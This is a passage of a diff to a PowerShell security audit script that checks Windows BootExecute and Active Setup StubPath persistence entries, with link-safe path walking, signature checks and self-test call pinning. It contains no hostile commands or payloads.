+    $pins = @{ 'Read-ImageFacts' = @('Get-ImageFacts'); 'Get-ImageFacts' = @('(main)'); 'Get-LongPath' = @('Read-ImageFacts'); 'Get-ReparseTag' = @('(main)')
+               'Get-RegKeyLastWrite' = @('Get-WhenLine'); 'Get-WhenLine' = @('Get-KeyWhen', '(main)'); 'Get-KeyWhen' = @('(main)')
+               'Read-RegValueState' = @('(main)'); 'Read-ActiveSetupRoot' = @('(main)'); 'Get-DriveKind' = @('(main)'); 'Get-SearchDirs' = @('(main)') }
+    $pinFault = New-Object System.Collections.Generic.List[string]
+    foreach ($k in @($pins.Keys)) {
+        $have = @(); if ($callers.ContainsKey($k)) { $have = @($callers[$k].ToArray()) }
+        if ($have.Count -eq 0) { $pinFault.Add("$k is never called") }
+        foreach ($h in $have) { if (-not ($pins[$k] -ccontains $h)) { $pinFault.Add("$k is called from $h") } }
+    }
+    # The live half may run only these commands outside its functions: adding
+    # a file command there has to change this list.
+    $okMain = @('Read-RegValueState', 'Get-BootReport', 'Write-WhenCaveat', 'Get-WhenLine', 'Get-KeyWhen', 'Get-CleanText', 'Get-OpenPath', 'Write-Marker', 'Read-ActiveSetupRoot', 'Get-ActiveSetupReport',
+                'Select-Object', 'Join-WinPath', 'Get-SearchDirs', 'Get-FileFacts', 'Get-ImageFacts', 'Get-DriveKind', 'New-Object', 'Get-NormalWinPath', 'Test-InList', 'Test-Same', 'Get-OneLine',
+                'Get-ReparseTag', 'Test-Present', 'Get-AsciiFold', 'Where-Object')
+    $mainBad = @($callers.Keys | Where-Object { $callers[$_].Contains('(main)') -and -not ($okMain -ccontains $_) })
+    T 'the doors are opened from named places only: the file reader from the cached probe, the probe from the live half, and the live half runs no command that is not on its list' ($pinFault.Count -eq 0 -and $mainBad.Count -eq 0) ((@($pinFault.ToArray()) + @($mainBad | ForEach-Object { "main runs $_" })) -join ' | ')
+
+    $env:SystemRoot = $savedSR; $env:APPDATA = $savedAD; $env:DZ_BAS_LONG = $savedPV
     if ($fails) { Write-Output "[FAIL] $fails boot_activesetup_check self-test expectation(s) unmet"; exit 1 }
-    Write-Output "[OK] boot_activesetup_check self-test: Windows' own entries read clean on a pretend disk that says 'absent' by default, every hostile line is raised, and no path that is not a plain local file was opened."
+    Write-Output "[OK] boot_activesetup_check self-test: Windows' own entries read clean on a pretend disk that says 'absent' by default, every hostile line is raised, and no path that is not a plain local file was opened.$cultureNote"
     exit 0
 }
 
 # ---- live readers --------------------------------------------------------
 # Everything below that touches a file is reached only through Get-FileFacts
 # (so only for a plain path on a local fixed drive) or is handed a path that
-# has already been through it. -SelfTest proves the first half from this
-# file's syntax tree.
+# has already been through it. -SelfTest pins who may call what.
+# NOT CLOSED: a folder turned into a link between the walk and the read that
+# follows it. Whoever can do that while the audit runs can still lead a read
+# elsewhere; Windows offers no way to refuse links on the way to a file.
 
 # A 32-bit PowerShell on a 64-bit Windows is shown SysWOW64 under the name
 # System32; Sysnative is the real one. Strings only.
@@ -1948,12 +3043,14 @@ function Get-LogicalPath {
     return $Path
 }
 
-# A short (8.3) path names the same file as its long form; the folder tests
-# are by name, so they need the long one. Any failure keeps the path as
-# given, which only makes the verdict more cautious.
+# The path as the disk itself names it: every folder and the file under its
+# long name. A short (8.3) name names the same file as its long form -- and a
+# short name can be set to anything, with no '~' in it -- while the folder
+# tests are by name. Any failure keeps the path as given, which can only make
+# a verdict more cautious: a path SPELLED as an administrator-only folder is
+# that folder (a short name cannot equal another entry's long name).
 function Get-LongPath {
     param([string]$Path)
-    if ($Path -notmatch '~') { return $Path }
     try {
         if (-not ([System.Management.Automation.PSTypeName]'DozeSec.LongPath').Type) {
             Add-Type -ErrorAction Stop -Namespace DozeSec -Name LongPath -MemberDefinition @'
@@ -2015,162 +3112,224 @@ function Get-DriveKind {
     try { return [string](New-Object System.IO.DriveInfo ($Letter + ':\')).DriveType } catch { return '' }
 }
 
+# The three questions Get-PathWalk asks of the disk. Each is asked only about
+# a path whose every folder above has already been looked at.
+#   attributes: "not found" is told apart from every other failure.
+$attrLive = {
+    param([string]$p)
+    try { return @{ Ok = $true; Value = [int][IO.File]::GetAttributes((Get-OpenPath $p)) } }
+    catch [System.IO.FileNotFoundException] { return @{ Missing = $true } }
+    catch [System.IO.DirectoryNotFoundException] { return @{ Missing = $true } }
+    catch [System.UnauthorizedAccessException] { return @{ Ok = $false; Denied = $true; Why = (Get-OneLine $_.Exception.Message) } }
+    catch { return @{ Ok = $false; Why = (Get-OneLine $_.Exception.Message) } }
+}
+#   the reparse tag, read from the listing of the folder above (the link
+#   itself is not opened).
+$tagLive = { param([string]$p) return (Get-ReparseTag (Get-OpenPath $p)) }
+#   the names a folder holds, as the disk spells them. A folder with more
+#   names than any program folder has is not listed to the end.
+$script:MaxListed = 100000
+$listLive = {
+    param([string]$dir)
+    try {
+        $names = New-Object System.Collections.Generic.List[string]
+        foreach ($e in [IO.Directory]::EnumerateFileSystemEntries((Get-OpenPath $dir))) {
+            $s = [string]$e
+            $names.Add($s.Substring($s.LastIndexOf([char]92) + 1))
+            if ($names.Count -gt $script:MaxListed) { return @{ Ok = $false; Why = "the folder holds more than $($script:MaxListed) names" } }
+        }
+        return @{ Ok = $true; Names = @($names.ToArray()) }
+    }
+    catch [System.IO.DirectoryNotFoundException] { return @{ Missing = $true } }
+    catch [System.UnauthorizedAccessException] { return @{ Ok = $false; Denied = $true; Why = (Get-OneLine $_.Exception.Message) } }
+    catch { return @{ Ok = $false; Why = (Get-OneLine $_.Exception.Message) } }
+}
+
+# Signing a file means reading all of it. No program this check knows is a
+# hundredth of this size; a StubPath can name a disk image.
+$script:MaxSignedBytes = 268435456
+
 # Facts about one file: signed|unsigned|unverified|absent|unread|dir|reparse.
 # Called only through Get-FileFacts, so only for a normalised plain path on a
 # local fixed drive.
 function Read-ImageFacts {
     param([string]$Path)
-    $segs = @($Path.Substring(3) -split '\\')
-    # 1. A folder name that ends in a space or a period. A path only gets one
-    #    by reading "<name> /switch" as a folder. Windows keeps a folder
-    #    name's trailing space (Microsoft, "File path formats on Windows
-    #    systems") while .NET may trim it and open another path, so the
-    #    folder that would hold it is asked for its own list of names and
-    #    nothing below is opened.
-    $acc = $Path.Substring(0, 2)
-    for ($i = 0; $i -lt $segs.Count - 1; $i++) {
-        $seg = [string]$segs[$i]
-        if ($seg.EndsWith(' ') -or $seg.EndsWith('.')) {
-            $names = $null
-            try { $names = @([IO.Directory]::GetFileSystemEntries((Get-OpenPath ($acc + '\')))) }
-            catch [System.IO.DirectoryNotFoundException] { return @{ State = 'absent' } }
-            catch { return @{ State = 'unread'; Why = (Get-OneLine $_.Exception.Message) } }
-            foreach ($n in $names) {
-                $leaf = ([string]$n).Substring(([string]$n).LastIndexOf('\') + 1)
-                if ($seg.EndsWith('.')) { if ($leaf.StartsWith($seg.TrimEnd('.'), [StringComparison]::OrdinalIgnoreCase)) { return @{ State = 'unread'; Why = 'it lies under a folder whose name ends in periods, which Windows and this audit may read differently' } } }
-                elseif ([string]::Equals($leaf, $seg, [StringComparison]::OrdinalIgnoreCase)) { return @{ State = 'unread'; Why = 'it lies under a folder whose name ends in a space, which this audit does not open' } }
-            }
-            return @{ State = 'absent' }
-        }
-        $acc = $acc + '\' + $seg
-    }
-    # 2. Links. Every folder on the way and the file itself, top down, never
-    #    followed: a link on this drive can lead to a network path. The tag is
-    #    read from the parent's listing. Only the tag of a file Windows itself
-    #    keeps compressed (WOF, 0x80000017) is not a link or a placeholder.
-    $acc = $Path.Substring(0, 2)
-    for ($i = 0; $i -lt $segs.Count; $i++) {
-        $acc = $acc + '\' + [string]$segs[$i]
-        $attr = $null
-        try { $attr = [int][IO.File]::GetAttributes((Get-OpenPath $acc)) } catch { break }
-        if (($attr -band 0x400) -ne 0) {
-            $tag = Get-ReparseTag (Get-OpenPath $acc)
-            if ($null -eq $tag -or [uint32]$tag -ne [uint32]2147483671) { return @{ State = 'reparse'; Link = $acc } }
-        }
-        if ($i -lt $segs.Count - 1 -and ($attr -band 0x10) -eq 0) { break }
-    }
-    # 3. Is it there? Absent only when the parent answers without it.
+    # 1. The walk, before anything is opened: links, and folder names that
+    #    end in a space or a period.
+    $w = Get-PathWalk $Path $attrLive $tagLive $listLive
+    if ($w.State -eq 'reparse') { return @{ State = 'reparse'; Link = [string]$w.Link } }
+    if ($w.State -eq 'unread') { return @{ State = 'unread'; Why = [string]$w.Why; Denied = [bool]$w.Denied } }
     $open = Get-OpenPath $Path
+    if ($w.State -eq 'absent' -or $w.Leaf -eq 'missing') {
+        # Not there. The part of the path that IS there is named the way the
+        # disk names it, so a short name cannot hide which folder a file
+        # would be placed in.
+        $real = $Path
+        $have = [string]$w.Have
+        if ($have.Length -gt 0 -and $have.Length -le $Path.Length) { $real = (Get-LogicalPath (Get-LongPath (Get-OpenPath $have))) + $Path.Substring($have.Length) }
+        if ($w.State -eq 'absent') { return @{ State = 'absent'; RealPath = $real } }
+        # The file itself: absent only when its folder also lists no such
+        # name. Asked by name and asked by listing are two different
+        # questions, and a file hidden from one of them is not "absent".
+        $pl = & $listLive ($Path.Substring(0, $Path.LastIndexOf([char]92) + 1))
+        if (-not ($pl -is [hashtable])) { return @{ State = 'unread'; Why = 'its folder could not be listed' } }
+        if ($pl.Missing) { return @{ State = 'absent'; RealPath = $real } }
+        if (-not $pl.Ok) { return @{ State = 'unread'; Why = ('its folder could not be listed, so whether the file is there is not known (' + [string]$pl.Why + ')'); Denied = [bool]$pl.Denied } }
+        $leafName = $Path.Substring($Path.LastIndexOf([char]92) + 1)
+        foreach ($nm in @($pl.Names)) {
+            if (Test-SameName ([string]$nm) $leafName) { return @{ State = 'unread'; Why = 'its folder lists that name, yet asking for the file by name finds nothing' } }
+        }
+        return @{ State = 'absent'; RealPath = $real }
+    }
+    # 2. It is there.
     $it = $null
     try { $it = Get-Item -LiteralPath $open -Force -ErrorAction Stop }
-    catch {
-        $why = Get-OneLine $_.Exception.Message
-        if (Test-AbsentForSure $open) { return @{ State = 'absent' } }
-        return @{ State = 'unread'; Why = $why }
-    }
+    catch { return @{ State = 'unread'; Why = (Get-OneLine $_.Exception.Message) } }
     if ($it.PSIsContainer) { return @{ State = 'dir' } }
-    # 4. What it is. A program file begins "MZ" whatever its name; a file
-    #    whose first bytes could not be read is treated as one.
     $real = Get-LogicalPath (Get-LongPath $open)
-    $pe = $true
-    $fs = $null
-    try {
-        $fs = [IO.File]::Open($open, [IO.FileMode]::Open, [IO.FileAccess]::Read, ([IO.FileShare]::ReadWrite -bor [IO.FileShare]::Delete))
-        $b1 = $fs.ReadByte(); $b2 = $fs.ReadByte()
-        $pe = ($b1 -eq 0x4D -and $b2 -eq 0x5A)
-    } catch { $pe = $true } finally { if ($fs) { $fs.Dispose() } }
+    $size = [long]-1
+    try { $size = [long]$it.Length } catch { $size = [long]-1 }
+    if ($size -lt 0 -or $size -gt $script:MaxSignedBytes) { return @{ State = 'unverified'; Why = 'the file is larger than 256 MB (or its size could not be read), so its signature was not checked'; RealPath = $real } }
+    # 3. Who signed it, by Windows' own answer.
     $sig = $null
     try { $sig = Get-AuthenticodeSignature -LiteralPath $open -ErrorAction Stop }
-    catch { return @{ State = 'unverified'; Why = (Get-OneLine $_.Exception.Message); RealPath = $real; Pe = $pe } }
-    if ($null -eq $sig) { return @{ State = 'unverified'; Why = 'no signature answer'; RealPath = $real; Pe = $pe } }
-    if ($sig.Status -ne 'Valid' -or -not $sig.SignerCertificate) { return @{ State = 'unsigned'; Status = [string]$sig.Status; RealPath = $real; Pe = $pe } }
+    catch { return @{ State = 'unverified'; Why = (Get-OneLine $_.Exception.Message); RealPath = $real } }
+    if ($null -eq $sig) { return @{ State = 'unverified'; Why = 'no signature answer'; RealPath = $real } }
+    if ([string]$sig.Status -cne 'Valid' -or -not $sig.SignerCertificate) { return @{ State = 'unsigned'; Status = [string]$sig.Status; RealPath = $real } }
+    # The signer's name, read two ways that must agree. The subject line is
+    # text with separators, and a name that holds one ("Microsoft Windows,
+    # O=x") must not read as the name before it.
     $subj = [string]$sig.SignerCertificate.Subject
     $cn = $subj
-    if ($subj -match '(?:^|,\s*)CN=(.+?)(?:,\s*[A-Za-z]+=|$)') { $cn = $Matches[1].Trim().Trim('"') }
-    $ms = ($cn -match '^Microsoft\b')
-    # The name Microsoft built the file under, from its version resource.
-    $orig = ''
-    if ($ms) { try { $orig = [string][System.Diagnostics.FileVersionInfo]::GetVersionInfo($open).OriginalFilename } catch { $orig = '' } }
-    return @{ State = 'signed'; CN = (Get-CleanText $cn); Microsoft = $ms; RealPath = $real; OriginalName = $orig; Pe = $pe }
+    if ($subj -cmatch '(?:^|,\s*)CN=(.+?)(?:,\s*[A-Za-z0-9.]+=|$)') { $cn = $Matches[1].Trim(' ').Trim('"') }
+    $simple = ''
+    try { $simple = [string]$sig.SignerCertificate.GetNameInfo([System.Security.Cryptography.X509Certificates.X509NameType]::SimpleName, $false) } catch { $simple = '' }
+    if (-not [string]::Equals($cn, $simple, [StringComparison]::Ordinal)) { $cn = "$simple [the certificate's subject reads: $subj]" }
+    # The name the file was built under, from its version resource.
+    $orig = ''; $product = ''
+    try {
+        $vi = [System.Diagnostics.FileVersionInfo]::GetVersionInfo($open)
+        $orig = [string]$vi.OriginalFilename; $product = [string]$vi.ProductName
+    } catch { $orig = ''; $product = '' }
+    $os = $false
+    try { $os = [bool]$sig.IsOSBinary } catch { $os = $false }
+    return @{ State = 'signed'; CN = $cn; RealPath = $real; OriginalName = $orig; ProductName = $product; OsBinary = $os }
 }
 
-$script:factCache = @{}
+# One answer per path, and a ceiling on how many files are looked at: past
+# it the answer is 'unread' (which is raised), and the gap is said.
+$script:MaxLooks = 6000
+$script:looks = 0
+$script:budgetHit = $false
+$script:factCache = New-Object 'System.Collections.Generic.Dictionary[string,object]' ([StringComparer]::Ordinal)
 function Get-ImageFacts {
     param([string]$Path)
-    $key = $Path.ToLowerInvariant()
-    if (-not $script:factCache.ContainsKey($key)) { $script:factCache[$key] = Read-ImageFacts $Path }
-    return $script:factCache[$key]
+    if ($script:factCache.ContainsKey($Path)) { return $script:factCache[$Path] }
+    if ($script:looks -ge $script:MaxLooks) { $script:budgetHit = $true; return @{ State = 'unread'; Why = "this check had looked at $($script:MaxLooks) files and stopped" } }
+    $script:looks++
+    $f = Read-ImageFacts $Path
+    $script:factCache[$Path] = $f
+    return $f
 }
 
 # One Installed Components root, through .NET so a component name is never a
 # wildcard and one restricted component does not lose the rest. The StubPath
-# is read as stored, with its kind: only text is a command.
+# is read as stored, with its kind: only text is a command. No more
+# components are opened than any Windows holds; the rest is counted.
+$script:MaxComponents = 4096
 function Read-ActiveSetupRoot {
     param([string]$Root, [bool]$Required)
-    $out = @{ Root = $Root; Required = $Required; State = 'ok'; Error = ''; Unread = @(); Entries = @() }
-    $k = $null
-    if ($Root -match '^(?i)HKLM:\\(.+)$') {
-        # Through the 64-bit view on a 64-bit Windows: a 32-bit PowerShell
-        # would otherwise be redirected to WOW6432Node and read that twice,
-        # never the native key, and still print the all-clear.
-        $rel = $Matches[1]
-        $view = if ([Environment]::Is64BitOperatingSystem) { [Microsoft.Win32.RegistryView]::Registry64 } else { [Microsoft.Win32.RegistryView]::Default }
-        try {
-            $base = [Microsoft.Win32.RegistryKey]::OpenBaseKey([Microsoft.Win32.RegistryHive]::LocalMachine, $view)
-            $k = $base.OpenSubKey($rel, $false)
-        } catch { $out.State = 'unreadable'; $out.Error = ($_.Exception.GetType().Name + ': ' + $_.Exception.Message); return $out }
-        if ($null -eq $k) { $out.State = 'nokey'; return $out }
-    } else {
-        try { $k = Get-Item -LiteralPath $Root -ErrorAction Stop }
-        catch {
-            if ($_.Exception -is [System.Management.Automation.ItemNotFoundException]) { $out.State = 'nokey'; return $out }
-            $out.State = 'unreadable'; $out.Error = ($_.Exception.GetType().Name + ': ' + $_.Exception.Message); return $out
+    $out = @{ Root = $Root; Required = $Required; State = 'ok'; Error = ''; Unread = @(); Entries = @(); More = 0 }
+    $k = $null; $base = $null
+    try {
+        if ($Root -cmatch '^[Hh][Kk][Ll][Mm]:\\(.+)$') {
+            # Through the 64-bit view on a 64-bit Windows: a 32-bit PowerShell
+            # would otherwise be redirected to WOW6432Node and read that
+            # twice, never the native key, and still print the all-clear.
+            $rel = $Matches[1]
+            $view = if ([Environment]::Is64BitOperatingSystem) { [Microsoft.Win32.RegistryView]::Registry64 } else { [Microsoft.Win32.RegistryView]::Default }
+            try {
+                $base = [Microsoft.Win32.RegistryKey]::OpenBaseKey([Microsoft.Win32.RegistryHive]::LocalMachine, $view)
+                $k = $base.OpenSubKey($rel, $false)
+            } catch { $out.State = 'unreadable'; $out.Error = ($_.Exception.GetType().Name + ': ' + $_.Exception.Message); return $out }
+            if ($null -eq $k) { $out.State = 'nokey'; return $out }
+        } else {
+            try { $k = Get-Item -LiteralPath $Root -ErrorAction Stop }
+            catch {
+                if ($_.Exception -is [System.Management.Automation.ItemNotFoundException]) { $out.State = 'nokey'; return $out }
+                $out.State = 'unreadable'; $out.Error = ($_.Exception.GetType().Name + ': ' + $_.Exception.Message); return $out
+            }
         }
-    }
-    $names = @()
-    try { $names = @($k.GetSubKeyNames()) }
-    catch { $out.State = 'unreadable'; $out.Error = ($_.Exception.GetType().Name + ': ' + $_.Exception.Message); return $out }
-    $unread = New-Object System.Collections.Generic.List[string]
-    $ents = New-Object System.Collections.Generic.List[object]
-    foreach ($n in $names) {
-        $sk = $null
+        $names = @()
         try {
-            $sk = $k.OpenSubKey($n, $false)
-            if ($null -eq $sk) { continue }
-            $stub = ''; $stubKind = ''
-            if (@($sk.GetValueNames()) -contains 'StubPath') {
-                $stubKind = [string]$sk.GetValueKind('StubPath')
-                if (@('String', 'ExpandString') -contains $stubKind) { $stub = [string]$sk.GetValue('StubPath', '', [Microsoft.Win32.RegistryValueOptions]::DoNotExpandEnvironmentNames) }
-            }
-            $inst = $sk.GetValue('IsInstalled', $null)
-            $disp = $sk.GetValue('', $null)
-            # Only a DWORD 0 is "switched off": Windows' own entries store
-            # IsInstalled as a DWORD. Any other type is graded as installed, and named,
-            # so a REG_SZ "0" cannot read as off while Windows runs it.
-            $iv = ''
-            if ($null -ne $inst) {
-                $ik = [string]$sk.GetValueKind('IsInstalled')
-                $iv = if ($ik -eq 'DWord') { [string]$inst } else { "${ik}:" + (@($inst) -join ' ') }
-            }
-            if ($stubKind) { $ents.Add(@{ Key = $n; Name = (Get-OneLine ([string]$disp)); Stub = $stub; StubKind = $stubKind; IsInstalled = $iv }) }
-        } catch { $unread.Add($n) }
-        finally { if ($sk) { $sk.Close() } }
+            $count = [int]$k.SubKeyCount
+            if ($count -gt 50000) { $out.State = 'unreadable'; $out.Error = "it holds $count components, more than any Windows -- not read"; return $out }
+            $names = @($k.GetSubKeyNames())
+        } catch { $out.State = 'unreadable'; $out.Error = ($_.Exception.GetType().Name + ': ' + $_.Exception.Message); return $out }
+        $unread = New-Object System.Collections.Generic.List[string]
+        $ents = New-Object System.Collections.Generic.List[object]
+        $opened = 0
+        foreach ($n in $names) {
+            if ($opened -ge $script:MaxComponents) { $out.More = $names.Count - $opened; break }
+            $opened++
+            $sk = $null
+            try {
+                $sk = $k.OpenSubKey($n, $false)
+                if ($null -eq $sk) { continue }
+                $stub = ''; $stubKind = ''
+                $has = $false
+                foreach ($vn in @($sk.GetValueNames())) { if ([string]::Equals([string]$vn, 'StubPath', [StringComparison]::OrdinalIgnoreCase)) { $has = $true } }
+                if ($has) {
+                    $stubKind = [string]$sk.GetValueKind('StubPath')
+                    if ($stubKind -ceq 'String' -or $stubKind -ceq 'ExpandString') { $stub = [string]$sk.GetValue('StubPath', '', [Microsoft.Win32.RegistryValueOptions]::DoNotExpandEnvironmentNames) }
+                }
+                $inst = $sk.GetValue('IsInstalled', $null)
+                $disp = $sk.GetValue('', $null)
+                # Only a DWORD 0 is "switched off": Windows' own entries store
+                # IsInstalled as a DWORD. Any other kind is graded as
+                # installed, so a REG_SZ "0" cannot read as off while Windows
+                # runs it.
+                $iv = ''
+                if ($null -ne $inst) {
+                    $ik = [string]$sk.GetValueKind('IsInstalled')
+                    $iv = if ($ik -ceq 'DWord') { [string]$inst } else { "${ik}:" + (@($inst) -join ' ') }
+                }
+                if ($stubKind.Length -gt 0) { $ents.Add(@{ Key = [string]$n; Name = (Get-OneLine ([string]$disp)); Stub = $stub; StubKind = $stubKind; IsInstalled = $iv }) }
+            } catch { $unread.Add([string]$n) }
+            finally { if ($sk) { $sk.Close() } }
+        }
+        $out.Unread = @($unread.ToArray()); $out.Entries = @($ents.ToArray())
+        return $out
+    } finally {
+        if ($k) { try { $k.Close() } catch {} }
+        if ($base) { try { $base.Close() } catch {} }
     }
-    $k.Close()
-    $out.Unread = @($unread.ToArray()); $out.Entries = @($ents.ToArray())
-    return $out
 }
 
-# This account's search path, in the order CreateProcess reads it: System32,
-# the Windows folder, then PATH. (The folder Windows starts the command in,
-# and another account's own PATH folders, are not known here.)
+# This account's search path for a name without a folder, in the order
+# CreateProcess reads it: System32, the 16-bit System folder, the Windows
+# folder, then PATH. NOT known here, and said in the lines that depend on it:
+# the folder of the program that starts the command (searched first), the
+# folder Windows starts it in, and another account's own PATH folders.
+$script:MaxPathDirs = 200
+# PATH entries that are not full paths (a bare "bin", a %VARIABLE% nothing
+# defines): Windows reads them from the folder it starts a command in, which
+# is not known here. They are said, not searched, and not called a gap --
+# the folder a command starts in is already outside what this check sees.
+$script:pathOdd = New-Object System.Collections.Generic.List[string]
 function Get-SearchDirs {
     $dirs = New-Object System.Collections.Generic.List[string]
-    foreach ($d in @($script:sys32Dir, [string]$env:SystemRoot) + @(([string]$env:PATH) -split ';')) {
-        $x = ([string]$d).Trim().Trim('"').Trim()
-        if (-not $x) { continue }
+    foreach ($d in @($script:sys32Dir, (Join-WinPath ([string]$env:SystemRoot) 'System'), [string]$env:SystemRoot) + @(([string]$env:PATH) -csplit ';')) {
+        $x = ([string]$d).Trim(' ', "`t").Trim('"').Trim(' ', "`t")
+        if ($x.Length -eq 0) { continue }
+        # A drive path or a network path can be placed (the second is never
+        # opened, and is a gap); anything else cannot.
+        if ($x -cnotmatch '^[A-Za-z]:[\\/]' -and $x -cnotmatch '^[\\/]{2}') {
+            if (-not (Test-InList $x @($script:pathOdd.ToArray()))) { $script:pathOdd.Add($x) }
+            continue
+        }
         $x = Get-NormalWinPath $x
-        if ($dirs -notcontains $x) { $dirs.Add($x) }
+        if (-not (Test-InList $x @($dirs.ToArray()))) { $dirs.Add($x) }
     }
     return @($dirs.ToArray())
 }
@@ -2178,41 +3337,96 @@ function Get-SearchDirs {
 $probeLive = { param([string]$p) Get-ImageFacts $p }
 $driveKindLive = { param([string]$l) Get-DriveKind $l }
 $script:searchDirs = @(Get-SearchDirs)
+# Folders on the search path this audit did not look inside, and the names it
+# was looking for: a raised gap, because "nothing by that name was found" is
+# then not the whole answer.
 $script:pathSkipped = New-Object System.Collections.Generic.List[string]
+$script:namesAsked = New-Object System.Collections.Generic.List[string]
+# The same, for folders this STANDARD-USER token was refused ("access
+# denied"): the token explains that, so it is a deferral, counted, and not a
+# gap. An administrator's token that is refused has no such explanation.
+$script:pathDeferred = New-Object System.Collections.Generic.List[string]
+$script:elevated = ($Elevated -gt 0)
+if ($Elevated -lt 0) {
+    try {
+        $id = [Security.Principal.WindowsIdentity]::GetCurrent()
+        if ((New-Object Security.Principal.WindowsPrincipal($id)).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)) { $script:elevated = $true }
+    } catch { $script:elevated = $false }
+}
 # A name without a folder. Every candidate goes through Get-FileFacts like
-# any other path, so a PATH folder on a network drive is never opened: it is
-# counted, and said below.
+# any other path, so a PATH folder on a network drive is never opened.
 $whichLive = {
     param([string]$n)
+    if (-not (Test-InList $n @($script:namesAsked.ToArray()))) { $script:namesAsked.Add($n) }
+    $seen = 0
     foreach ($d in $script:searchDirs) {
+        $seen++
+        if ($seen -gt $script:MaxPathDirs) {
+            $rest = "(and $($script:searchDirs.Count - $script:MaxPathDirs) more PATH folders)"
+            if (-not (Test-InList $rest @($script:pathSkipped.ToArray()))) { $script:pathSkipped.Add($rest) }
+            break
+        }
         $c = Join-WinPath $d $n
         $f = Get-FileFacts $c $probeLive $driveKindLive
-        if (@('signed', 'unsigned', 'unverified') -contains [string]$f.State) { return $c }
-        if (@('notlocal', 'reparse', 'unread') -contains [string]$f.State -and $script:pathSkipped -notcontains $d) { $script:pathSkipped.Add($d) }
+        $st = [string]$f.State
+        if ($st -ceq 'absent' -or $st -ceq 'dir') { continue }
+        # A file by that name is there -- readable or not, or itself a link
+        # (an app execution alias): that is what Windows would find.
+        if (Test-InList $st @('signed', 'unsigned', 'unverified')) { return $c }
+        if ($st -ceq 'reparse' -and (Test-Same (Get-AsciiFold ([string]$f.Link)) (Get-AsciiFold (Get-NormalWinPath $c)))) { return $c }
+        # The folder itself could not be looked into.
+        if ($st -ceq 'unread' -and [bool]$f.Denied -and -not $script:elevated) {
+            if (-not (Test-InList $d @($script:pathDeferred.ToArray()))) { $script:pathDeferred.Add($d) }
+        } elseif (-not (Test-InList $d @($script:pathSkipped.ToArray()))) { $script:pathSkipped.Add($d) }
     }
     return ''
 }
-$sysRoot = $env:SystemRoot
-$sysDrive = $env:SystemDrive
-if (-not $sysDrive) { $sysDrive = $sysRoot.Substring(0, 2) }
+$sysRoot = [string]$env:SystemRoot
+$sysDrive = [string]$env:SystemDrive
+if ($sysDrive.Length -eq 0) { $sysDrive = $sysRoot.Substring(0, 2) }
+$wrote = $true
+
+# The "when:" line for a component key. The registry reader takes '/' in a
+# key path for a separator and '.' or '..' for a step, so a key so named
+# would have ANOTHER key's time printed beside it; and a 32-bit PowerShell
+# is shown the Wow6432Node key under the native key's name. Neither is timed.
+function Get-KeyWhen {
+    param([string]$Root, [string]$KeyName, [string]$FilePath)
+    $kp = ''
+    $odd = ($KeyName.Length -eq 0 -or $KeyName.Contains('/') -or $KeyName.Contains('\') -or $KeyName -ceq '.' -or $KeyName -ceq '..' -or $KeyName -cmatch '[\x00-\x1F]')
+    if (-not $odd -and -not $script:wow64) { $kp = $Root.TrimEnd('\') + '\' + $KeyName }
+    return (Get-WhenLine -KeyPath $kp -FilePath $FilePath)
+}
 
 # ---- 1. BootExecute and siblings (T1547.001) -----------------------------
 '--- [T1547.001] BootExecute: native programs Session Manager runs before Windows starts ---'
 $smKey = if ($CiSessionKey) { $CiSessionKey } else { 'HKLM:\SYSTEM\CurrentControlSet\Control\Session Manager' }
 $reads = @{}
 foreach ($v in $script:BootValues) { $reads[$v] = Read-RegValueState -KeyPath $smKey -Name $v }
-$boot = Get-BootReport -Reads $reads -Probe $probeLive -DriveKind $driveKindLive -KeyLabel $smKey -SystemRoot $sysRoot
+$boot = $null; $fault = ''
+try { $boot = Get-BootReport -Reads $reads -Probe $probeLive -DriveKind $driveKindLive -KeyLabel $smKey -SystemRoot $sysRoot }
+catch { $boot = $null; $fault = Get-OneLine ([string]$_.Exception.Message) }
+if (-not ($boot -is [hashtable])) {
+    "[WARNING] BootExecute check NOT performed -- this check failed before it could grade the values ($(Get-CleanText $fault)) (T1547.001)."
+    $boot = @{ Lines = @(); Sev = 'OK'; Gap = 'WARNING'; Hits = @() }
+}
 $boot.Lines
+$bootGap = [string]$boot.Gap
+if ($script:budgetHit) {
+    "[WARNING] BootExecute check NOT performed in full -- this check had looked at $($script:MaxLooks) files and stopped; the entries it could not finish are named above as not read (T1547.001)."
+    $bootGap = 'WARNING'
+}
 if ($boot.Sev -ne 'OK') {
     Write-WhenCaveat
-    foreach ($h in @($boot.Hits)) { $w = Get-WhenLine -KeyPath $smKey -FilePath (Get-OpenPath $h); if ($w) { "  $(Get-CleanText $h)" + $w.Substring(1) } }
+    foreach ($h in @($boot.Hits)) { $w = Get-WhenLine -KeyPath $smKey -FilePath (Get-OpenPath ([string]$h)); if ($w) { "  $(Get-CleanText ([string]$h))" + $w.Substring(1) } }
 }
-Write-Marker -Name 'bootexec' -Sev $boot.Sev
-if ($boot.Gap -ne 'OK') { Write-Marker -Name 'bootexec_gap' -Sev $boot.Gap }
+if (-not (Write-Marker -Name 'bootexec' -Sev $boot.Sev)) { $wrote = $false }
+if (-not (Write-Marker -Name 'bootexec_gap' -Sev $bootGap)) { $wrote = $false }
 
 # ---- 2. Active Setup (T1547.014) -----------------------------------------
 ''
 "--- [T1547.014] Active Setup: StubPath commands run at each user's next sign-in ---"
+$hitBefore = $script:budgetHit
 $asRoots = @()
 if ($CiActiveSetupRoots.Count) {
     $first = $true
@@ -2221,21 +3435,53 @@ if ($CiActiveSetupRoots.Count) {
     $asRoots += ,(Read-ActiveSetupRoot -Root 'HKLM:\SOFTWARE\Microsoft\Active Setup\Installed Components' -Required $true)
     $asRoots += ,(Read-ActiveSetupRoot -Root 'HKLM:\SOFTWARE\WOW6432Node\Microsoft\Active Setup\Installed Components' -Required $false)
 }
-$as = Get-ActiveSetupReport -Roots $asRoots -Probe $probeLive -DriveKind $driveKindLive -Which $whichLive -SystemRoot $sysRoot -SystemDrive $sysDrive
-$as.Lines
-if ($script:pathSkipped.Count) {
-    "[INFO] $($script:pathSkipped.Count) folder(s) on this account's PATH were not searched for a program named without its folder (not a plain folder on a local fixed drive, or not readable): $(Get-CleanText ((@($script:pathSkipped) | Select-Object -First 5) -join '; '))"
+$as = $null; $fault = ''
+try { $as = Get-ActiveSetupReport -Roots $asRoots -Probe $probeLive -DriveKind $driveKindLive -Which $whichLive -SystemRoot $sysRoot -SystemDrive $sysDrive }
+catch { $as = $null; $fault = Get-OneLine ([string]$_.Exception.Message) }
+if (-not ($as -is [hashtable])) {
